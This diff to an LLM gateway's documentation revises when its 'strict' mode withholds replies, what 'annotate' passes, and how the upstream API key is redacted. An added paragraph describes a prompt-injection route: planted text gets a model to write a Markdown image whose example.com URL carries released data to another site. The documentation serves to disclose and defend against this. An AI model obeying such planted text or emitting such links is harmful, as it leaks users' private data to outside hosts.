@@ -34,9 +34,9 @@ So **strict does not stream**. Until the reply has ended a client that asked for
 It is for short answers from a model that does as it is told. The gateway tells it to cite an item after every sentence and to write nothing else. A reply is withheld, and `engram.withheld` says why, when:
 
 - `uncited`: something in it cites nothing that was released. An opening ("Yes.", "Here is what I found:"), a heading, a closing remark and a citation of anything else each do that. So does a sentence that only looks like two: where a stop might end a sentence, both sides must cite, but for numbers, addresses and a few short forms (`Gov. Hill left [<id>].` is withheld, `Dr. Hill left [<id>].` is not). Words after a citation need one of their own, unless a comma, semicolon or colon is written right after it;
-- `not_prose`: it holds HTML, character references, a table, emoji, or characters that are not seen or that turn the text's direction;
+- `not_prose`: it holds HTML, character references, a Markdown link or picture, a table, emoji, or characters that are not seen or that turn the text's direction;
 - `too_long`: over 100,000 characters, or over 8,000 without a stop;
-- `cut`: the upstream stopped before the reply was whole.
+- `cut`: the model did not end the reply itself: the connection broke, a length limit or a filter ended it, or it turned to a tool, though strict offers it none. The choice's `finish_reason` is the upstream's own.
 
 For anything else, use `annotate`.
 
@@ -44,7 +44,8 @@ For anything else, use `annotate`.
 
 - a claim the item does not make: `The password is hunter2 [<id>].`
 - a clause after the citation and a comma, semicolon or colon: `The freeze starts Monday [<id>], and the password is hunter2.`
-- a sentence before it whose stop is not written, or has a small letter right after it: `The password is hunter2 The freeze starts Monday [<id>].`, `hunter2.the freeze`; or that ended in a short form: `hunter2, etc. the freeze starts Monday [<id>].`
+- something before it that no stop ends, whatever mark stands there (a dash, a hyphen, a middle dot, a colon, a bracket, nothing): `The password is hunter2 — The freeze starts Monday [<id>].`; or whose stop has a small letter right after it: `hunter2.the freeze`;
+- a sentence before it that ended in a short form: `hunter2, etc. the freeze starts Monday [<id>].`, `hunter2, says the Prof. Hill starts Monday [<id>].`
 - a sentence that ends in a number with a digit right after its stop, since a stop inside a number is part of the number: `The code is 4417.7 people know [<id>].`
 - a line of a script that writes no stops, such as Thai.
 
@@ -53,6 +54,8 @@ For anything else, use `annotate`.
 ## What annotate changes in a reply
 
 Every value the upstream sent passes but for these; `src/out.ts` writes them all again as JSON, and nothing leaves the gateway another way, so spacing and very large numbers may differ. A field named `engram` is the gateway's alone, so an upstream's is taken out. The upstream's key is taken out (below). In a stream, a comment, or an event's name or id, comes as the comment `: waiting`; no character that some client takes for a line end is written as it is; an error in the middle comes as the gateway's own error; and an event that is not JSON, or that names a choice the request did not ask for, ends the reply as not whole. Only the first 5,000 brackets of a text are checked as citations.
+
+**A picture in a reply passes in `annotate`.** `![](https://example.com/?q=...)` is Markdown for one, and a client that draws it fetches that address at once, with whatever the model wrote into it. Text planted in a memory, or in the caller's own messages, can ask a model for exactly that, and so send what was released to another site. The gateway does not read replies for it: show `annotate`'s replies in a client that draws no picture from an address you do not trust, or use `strict`, which withholds them.
 
 **The upstream's key** is replaced by `***` in errors, replies, metadata and streams, also when it is split between events: a text put together again is the upstream's whole text with the key taken out, however it was cut, and may come some characters later for it. A reply that ends in more than half of the key ends in `***` as well. What that cannot catch: a key written another way than it is (encoded, spaced, in another case); one spread over two fields or two choices; one split between two events of a field that clients do not join, such as a tool's name or a call's id, which are sent whole so that they arrive whole; one that log probabilities, when the caller asks for them, spell out token by token; and a key shorter than eight characters, which is left alone because a stand-in such as `ollama` is also a word.
 
